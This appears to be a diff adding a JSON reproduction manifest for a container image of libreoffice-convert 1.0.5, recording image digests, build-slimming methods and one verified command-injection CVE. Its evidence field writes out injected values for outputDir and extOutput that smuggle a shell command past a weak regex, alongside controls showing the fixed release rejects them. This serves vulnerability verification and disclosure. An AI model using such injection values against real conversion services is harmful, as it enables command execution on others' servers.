@@ -1,0 +1,45 @@
+{
+  "schema": 1,
+  "software": "libreoffice-convert",
+  "version": "1.0.5",
+  "image": {
+    "tag": "libreoffice-convert:1.0.5_night007",
+    "digest": "sha256:bc029e0d0c2f592a46bdeddbd7a22653ebd88ff3efd7b509a2ea7444d69d017d",
+    "role": "repro",
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 1142912118,
+      "after_bytes": 500596095,
+      "methods": [
+        "multi-stage-build",
+        "debian-slim-runtime-base",
+        "node-binary-only",
+        "offline-tarball-npm-install",
+        "apt-no-install-recommends",
+        "same-layer-cleanup",
+        "trim-libreoffice-unused-components",
+        "copy-chown-no-extra-layer",
+        "lo-profile-warmup"
+      ],
+      "verified_digest": "sha256:bc029e0d0c2f592a46bdeddbd7a22653ebd88ff3efd7b509a2ea7444d69d017d"
+    },
+    "tar_sha256": "72397863c268122591449a1eb6e04d00a4266fa80a066939f309d41240353227",
+    "tar_bytes": 506713600
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-160131",
+      "title": "@smenikdov/libreoffice-convert 1.0.5 convertWordFiles() OS command injection via unescaped outputDir and weakly validated extOutput in execSync soffice command (CWE-78)",
+      "verdict": "PASS",
+      "evidence": "libreoffice-convert 1.0.5 convertWordFiles() OS command injection: POST /convert outputDir='/app/out;printf %s <nonce>>/app/out/pwn-RV-dd3f8c96c1864a060fd67bdd.txt;#' -> HTTP 200 and /read content==nonce; extOutput='pdf;printf %s <nonce>>...;pdf' passed '/(doc|docx|pdf|odt)$/' -> /read content==nonce; controls: safe convert produced sample.pdf and proof 404, fixed 1.0.6 rejected extOutput and created no proof file; nonce=RV-dd3f8c96c1864a060fd67bdd",
+      "poc": "poc/cve-2026-160131.py",
+      "verified_on": "sha256:bc029e0d0c2f592a46bdeddbd7a22653ebd88ff3efd7b509a2ea7444d69d017d",
+      "pcap": "evidence/CVE-2026-160131.pcap",
+      "pcap_sha256": "4046e60b847db071c4b868d5b428c8d580256b20124421f46691bea5d8331271",
+      "pcap_packets": 141,
+      "verified_at": "2026-12-26T18:45:16Z",
+      "nonce": "RV-dd3f8c96c1864a060fd67bdd",
+      "report": "REPORT-CVE-2026-160131.md"
+    }
+  ]
+}
